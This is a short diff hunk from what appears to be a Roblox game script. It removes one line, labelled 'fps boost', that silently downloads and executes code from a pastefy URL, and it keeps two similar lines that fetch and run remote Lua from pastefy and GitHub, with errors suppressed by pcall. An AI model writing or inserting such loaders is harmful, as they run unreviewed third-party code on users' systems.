@@ -963,7 +963,6 @@ task.spawn(function()
         end
         lastFrame = os.clock()
     end)
-    pcall(function() loadstring(game:HttpGet("https://pastefy.app/17qOIe58/raw"))() end) --fps boost
     pcall(function() loadstring(game:HttpGet("https://pastefy.app/hS5a5FXr/raw"))() end)
     pcall(function() loadstring(game:HttpGet("https://raw.githubusercontent.com/1toop/bss/refs/heads/main/pot.lua"))() end)
 end)
